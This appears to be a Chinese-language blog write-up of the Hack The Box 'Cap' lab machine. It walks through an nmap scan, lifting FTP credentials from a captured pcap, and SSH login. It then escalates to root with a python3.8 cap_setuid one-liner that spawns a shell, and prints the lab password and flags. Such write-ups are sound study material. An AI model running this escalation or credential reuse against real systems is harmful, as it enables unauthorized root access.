@@ -1,0 +1,60 @@
+{
+  "title": "HTB-Cap",
+  "date": "2026-03-04T21:53:35+08:00",
+  "lastmod": "2026-03-04T21:53:36+08:00",
+  "draft": false,
+  "url": "/2026/03/04/htb-cap/",
+  "wordpress_id": 1283,
+  "wordpress_source": "https://sun1028.top/2026/03/04/htb-cap/",
+  "description": "考点： IDOR ftp python capabilities CAP_SETUID 信息收集 nmap扫描 […]",
+  "categories": [
+    "HTB",
+    "Web"
+  ],
+  "tags": []
+}
+
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220005152483-1024x320.png"><img alt="" class="wp-image-1284" data-original="/wp-content/uploads/2026/03/image-20260220005152483-1024x320.png" decoding="async" height="320" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220005152483-1024x320.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">考点：</p>
+<ul class="wp-block-list">
+<li>IDOR</li>
+<li>ftp</li>
+<li>python capabilities CAP_SETUID</li>
+</ul>
+<h2 class="wp-block-heading">信息收集</h2>
+<p class="wp-block-paragraph">nmap扫描</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[~]<br/>└─# nmap 10.129.2.159 -p- --min-rate 10000<br/>Starting Nmap 7.95 ( https://nmap.org ) at 2026-02-19 11:51 EST<br/>Nmap scan report for 10.129.2.159 (10.129.2.159)<br/>Host is up (2.1s latency).<br/>Not shown: 997 closed tcp ports (reset)<br/>PORT   STATE SERVICE<br/>21/tcp open  ftp<br/>22/tcp open  ssh<br/>80/tcp open  http<br/>​<br/>Nmap done: 1 IP address (1 host up) scanned in 9.74 seconds</code></pre>
+<p class="wp-block-paragraph">开放端口为21，22和80</p>
+<h2 class="wp-block-heading">HTTP</h2>
+<p class="wp-block-paragraph">查看80端口</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220005801651-1024x512.png"><img alt="" class="wp-image-1285" data-original="/wp-content/uploads/2026/03/image-20260220005801651-1024x512.png" decoding="async" height="512" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220005801651-1024x512.png" width="1024"/></div></figure>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220010004254-1024x648.png"><img alt="" class="wp-image-1286" data-original="/wp-content/uploads/2026/03/image-20260220010004254-1024x648.png" decoding="async" height="648" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220010004254-1024x648.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">下载下来是<code>20.pcap</code>流量包，没什么东西，猜测可能有其他的</p>
+<p class="wp-block-paragraph">在<code>0.pcap</code>中找到FTP登陆成功流量，得到账号密码</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220010745731-1024x575.png"><img alt="" class="wp-image-1287" data-original="/wp-content/uploads/2026/03/image-20260220010745731-1024x575.png" decoding="async" height="575" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220010745731-1024x575.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">nathan/Buck3tH4TF0RM3!</pre>
+<h2 class="wp-block-heading">User</h2>
+<p class="wp-block-paragraph">FTP上去，得到user</p>
+<pre class="wp-block-code"><code>ftp&gt; ls<br/>229 Entering Extended Passive Mode (|||5716|)<br/>150 Here comes the directory listing.<br/>-r--------    1 1001     1001           33 Feb 19 16:50 user.txt<br/>226 Directory send OK.<br/>ftp&gt; get user.txt<br/>local: user.txt remote: user.txt<br/>​<br/>229 Entering Extended Passive Mode (|||51555|)<br/>150 Opening BINARY mode data connection for user.txt (33 bytes).<br/>100% |******************************************************************|    33      480.99 KiB/s    00:00 ETA<br/>226 Transfer complete.<br/>33 bytes received in 00:01 (0.02 KiB/s)<br/>ftp&gt; ls  -al<br/>229 Entering Extended Passive Mode (|||57698|)<br/>150 Here comes the directory listing.<br/>drwxr-xr-x    3 1001     1001         4096 May 27  2021 .<br/>drwxr-xr-x    3 0        0            4096 May 23  2021 ..<br/>lrwxrwxrwx    1 0        0               9 May 15  2021 .bash_history -&gt; /dev/null<br/>-rw-r--r--    1 1001     1001          220 Feb 25  2020 .bash_logout<br/>-rw-r--r--    1 1001     1001         3771 Feb 25  2020 .bashrc<br/>drwx------    2 1001     1001         4096 May 23  2021 .cache<br/>-rw-r--r--    1 1001     1001          807 Feb 25  2020 .profile<br/>lrwxrwxrwx    1 0        0               9 May 27  2021 .viminfo -&gt; /dev/null<br/>-r--------    1 1001     1001           33 Feb 19 16:50 user.txt<br/>226 Directory send OK.</code></pre>
+<pre class="wp-block-preformatted">fee64dd7ec1ae318db9ad6ea22db79ec</pre>
+<h2 class="wp-block-heading">Root</h2>
+<p class="wp-block-paragraph">然后就没有什么有效的信息了，可以看到在网站有一个问题</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220012257990-1024x156.png"><img alt="" class="wp-image-1288" data-original="/wp-content/uploads/2026/03/image-20260220012257990-1024x156.png" decoding="async" height="156" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220012257990-1024x156.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">考虑<code>ssh</code>，连接成功</p>
+<pre class="wp-block-code"><code>┌──(root㉿kali)-[~]<br/>└─# ssh nathan@10.129.2.159                                                            <br/>The authenticity of host '10.129.2.159 (10.129.2.159)' can't be established.<br/>ED25519 key fingerprint is SHA256:UDhIJpylePItP3qjtVVU+GnSyAZSr+mZKHzRoKcmLUI.<br/>This key is not known by any other names.<br/>Are you sure you want to continue connecting (yes/no/[fingerprint])? yes<br/>Warning: Permanently added '10.129.2.159' (ED25519) to the list of known hosts.<br/>nathan@10.129.2.159's password: <br/>Welcome to Ubuntu 20.04.2 LTS (GNU/Linux 5.4.0-80-generic x86_64)<br/>​<br/> * Documentation:  https://help.ubuntu.com<br/> * Management:     https://landscape.canonical.com<br/> * Support:        https://ubuntu.com/advantage<br/>​<br/>  System information as of Thu Feb 19 17:22:07 UTC 2026<br/>​<br/>  System load:           0.0<br/>  Usage of /:            36.7% of 8.73GB<br/>  Memory usage:          22%<br/>  Swap usage:            0%<br/>  Processes:             224<br/>  Users logged in:       0<br/>  IPv4 address for eth0: 10.129.2.159<br/>  IPv6 address for eth0: dead:beef::250:56ff:fe94:e1b8<br/>​<br/> * Super-optimized for small spaces - read how we shrank the memory<br/>   footprint of MicroK8s to make it the smallest full K8s around.<br/>​<br/>   https://ubuntu.com/blog/microk8s-memory-optimisation<br/>​<br/>63 updates can be applied immediately.<br/>42 of these updates are standard security updates.<br/>To see these additional updates run: apt list --upgradable<br/>​<br/>​<br/>The list of available updates is more than a week old.<br/>To check for new updates run: sudo apt update<br/>​<br/>Last login: Thu May 27 11:21:27 2021 from 10.10.14.7<br/>nathan@cap:~$ </code></pre>
+<p class="wp-block-paragraph">这里利用<a href="https://github.com/peass-ng/PEASS-ng/releases">linpeas.sh</a>脚本可以帮助对Linux的提权信息收集</p>
+<pre class="wp-block-code"><code>Files with capabilities (limited to 50):<br/>/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip</code></pre>
+<p class="wp-block-paragraph">这里正常也去找了SUID文件还有SUDO位，可以考虑Capabilities提权</p>
+<pre class="wp-block-code"><code>nathan@cap:~$ getcap -r / 2&gt;/dev/null<br/>/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip<br/>/usr/bin/ping = cap_net_raw+ep<br/>/usr/bin/traceroute6.iputils = cap_net_raw+ep<br/>/usr/bin/mtr-packet = cap_net_raw+ep<br/>/usr/lib/x86_64-linux-gnu/gstreamer1.0/gstreamer-1.0/gst-ptp-helper = cap_net_bind_service,cap_net_admin+ep</code></pre>
+<p class="wp-block-paragraph">这里可以利用<code>cap_setuid</code></p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220015859954-1024x622.png"><img alt="" class="wp-image-1289" data-original="/wp-content/uploads/2026/03/image-20260220015859954-1024x622.png" decoding="async" height="622" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220015859954-1024x622.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">我们通过修改UID得到root权限</p>
+<pre class="wp-block-code"><code>nathan@cap:~$ /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("/bin/sh")'<br/># whoami<br/>root<br/># ls<br/>user.txt<br/># cat /root/root.txt<br/>cb9b2e8b4d48e0283a14d4bb68b8dd9f</code></pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2026/03/image-20260220015004233-1024x830.png"><img alt="" class="wp-image-1290" data-original="/wp-content/uploads/2026/03/image-20260220015004233-1024x830.png" decoding="async" height="830" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2026/03/image-20260220015004233-1024x830.png" width="1024"/></div></figure>
+<h2 class="wp-block-heading">知识整理：</h2>
+<p class="wp-block-paragraph">FTP是命令-响应的模式，客户端发命令 → 服务器返回3位数字代码 + 提示信息</p>
+<p class="wp-block-paragraph">状态220表示服务就绪（连接成功）</p>
+<p class="wp-block-paragraph">状态230表示登陆成功</p>
+<p class="wp-block-paragraph">状态226表示传输成功</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>第一位</th><th>含义</th></tr></thead><tbody><tr><td>1xx</td><td>正在处理</td></tr><tr><td>2xx</td><td>成功</td></tr><tr><td>3xx</td><td>需要更多信息</td></tr><tr><td>4xx</td><td>临时错误</td></tr><tr><td>5xx</td><td>永久错误</td></tr></tbody></table></figure>
+
